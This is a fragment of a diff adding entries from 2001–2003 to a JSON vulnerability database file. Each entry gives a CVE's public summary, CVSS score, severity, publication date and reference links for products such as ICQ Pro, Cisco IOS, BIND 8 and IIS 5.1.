+        "http://marc.info/?l=bugtraq&m=105216842131995&w=2",
+        "http://www.coresecurity.com/common/showdoc.php?idx=315&idxseccion=10",
+        "http://www.securityfocus.com/bid/7462",
+        "http://www.securityfocus.com/bid/7463"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0237",
+      "summary": "The \"ICQ Features on Demand\" functionality for Mirabilis ICQ Pro 2003a does not properly verify the authenticity of software upgrades, which allows remote attackers to install arbitrary software via a spoofing attack.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-05-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0051.html",
+        "http://marc.info/?l=bugtraq&m=105216842131995&w=2",
+        "http://www.coresecurity.com/common/showdoc.php?idx=315&idxseccion=10",
+        "http://www.securityfocus.com/bid/7464",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11944"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0238",
+      "summary": "The Message Session window in Mirabilis ICQ Pro 2003a allows remote attackers to cause a denial of service (CPU consumption) by spoofing the address of an ADS server and sending HTML with a -1 width in a table tag.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-05-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0051.html",
+        "http://marc.info/?l=bugtraq&m=105216842131995&w=2",
+        "http://www.coresecurity.com/common/showdoc.php?idx=315&idxseccion=10",
+        "http://www.securityfocus.com/bid/7465",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11947"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0239",
+      "summary": "icqateimg32.dll parsing/rendering library in Mirabilis ICQ Pro 2003a allows remote attackers to cause a denial of service via malformed GIF89a headers that do not contain a GCT (Global Color Table) or an LCT (Local Color Table) after an Image Descriptor.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-05-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0051.html",
+        "http://marc.info/?l=bugtraq&m=105216842131995&w=2",
+        "http://www.coresecurity.com/common/showdoc.php?idx=315&idxseccion=10",
+        "http://www.securityfocus.com/bid/7466",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11948"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1434",
+      "summary": "Cisco IOS 12.0(5)XU through 12.1(2) allows remote attackers to read system administration and topology information via an \"snmp-server host\" command, which creates a readable \"community\" community string if one has not been previously created.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-02-28",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.cisco.com/warp/public/707/ios-snmp-community-vulns-pub.shtml",
+        "http://www.kb.cert.org/vuls/id/848944",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6178",
+        "http://www.cisco.com/warp/public/707/ios-snmp-community-vulns-pub.shtml",
+        "http://www.kb.cert.org/vuls/id/848944"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1462",
+      "summary": "details2.php in OrganicPHP PHP-affiliate 1.0, and possibly later versions, allows remote attackers to modify information of other users by modifying certain hidden form fields.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-06-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0141.html",
+        "http://www.iss.net/security_center/static/9858.php",
+        "http://www.securityfocus.com/bid/5482",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0141.html",
+        "http://www.iss.net/security_center/static/9858.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1463",
+      "summary": "Symantec Raptor Firewall 6.5 and 6.5.3, Enterprise Firewall 6.5.2 and 7.0, VelociRaptor Models 500/700/1000 and 1100/1200/1300, and Gateway Security 5110/5200/5300 generate easily predictable initial sequence numbers (ISN), which allows remote attackers to spoof connections.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-06-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0492.html",
+        "http://www.osvdb.org/855",
+        "http://www.securityfocus.com/bid/5387",
+        "http://www.symantec.com/techsupp/bulletin/archive/firewall/082002firewall.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/12836"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1717",
+      "summary": "Microsoft Internet Information Server (IIS) 5.1 allows remote attackers to view path information via a GET request to (1) /_vti_pvt/access.cnf, (2) /_vti_pvt/botinfs.cnf, (3) /_vti_pvt/bots.cnf, or (4) /_vti_pvt/linkinfo.cnf.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": "CWE-200",
+      "references": [
+        "http://online.securityfocus.com/archive/1/255555",
+        "http://online.securityfocus.com/archive/1/256125",
+        "http://www.securityfocus.com/bid/4078",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/8174",
+        "http://online.securityfocus.com/archive/1/255555"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0010",
+      "summary": "Buffer overflow in transaction signature (TSIG) handling code in BIND 8 allows remote attackers to gain root privileges.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2001-02-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.cert.org/advisories/CA-2001-02.html",
+        "http://www.debian.org/security/2001/dsa-026",
+        "http://www.nai.com/research/covert/advisories/047.asp",
+        "http://www.redhat.com/support/errata/RHSA-2001-007.html",
+        "http://www.securityfocus.com/bid/2302"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0355",
+      "summary": "Novell Groupwise 5.5 (sp1 and sp2) allows a remote user to access arbitrary files via an implementation error in Groupwise system policies.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-06-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=98185226715517&w=2",
+        "http://marc.info/?l=bugtraq&m=98185226715517&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0648",
+      "summary": "Directory traversal vulnerability in PHProjekt 2.1 and earlier allows a remote attacker to conduct unauthorized activities via a dot dot (..) attack on the file module.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-09-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/184215",
+        "http://www.securityfocus.com/bid/2702",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6522",
+        "http://www.securityfocus.com/archive/1/184215",
+        "http://www.securityfocus.com/bid/2702"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0649",
+      "summary": "Personal Web Sharing 1.5.5 allows a remote attacker to cause a denial of service via a long HTTP request.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-09-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/184548",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6536",
+        "http://www.securityfocus.com/archive/1/184548",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6536"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0650",
+      "summary": "Cisco devices IOS 12.0 and earlier allow a remote attacker to cause a crash, or bad route updates, via malformed BGP updates with unrecognized transitive attribute.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-09-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://ciac.llnl.gov/ciac/bulletins/l-082.shtml",
+        "http://www.cisco.com/warp/public/707/ios-bgp-attr-corruption-pub.shtml",
+        "http://www.kb.cert.org/vuls/id/106392",
+        "http://www.osvdb.org/1830",
+        "http://www.securityfocus.com/bid/2733"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1075",
+      "summary": "poprelayd script before 2.0 in Cobalt RaQ3 servers allows remote attackers to bypass authentication for relaying by causing a \"POP login by user\" string that includes the attacker's IP address to be injected into the maillog log file.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-07-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-07/0064.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-07/0150.html",
+        "http://www.securityfocus.com/bid/2986",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6806",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-07/0064.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1522",
+      "summary": "Cross-site scripting (XSS) vulnerability in im.php in IMessenger for PHP-Nuke allows remote attackers to inject arbitrary web script or HTML via a message.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vuln-dev/2001-q4/0848.html",
+        "http://archives.neohapsis.com/archives/vuln-dev/2001-q4/0851.html",
+        "http://archives.neohapsis.com/archives/vuln-dev/2001-q4/0848.html",
+        "http://archives.neohapsis.com/archives/vuln-dev/2001-q4/0851.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
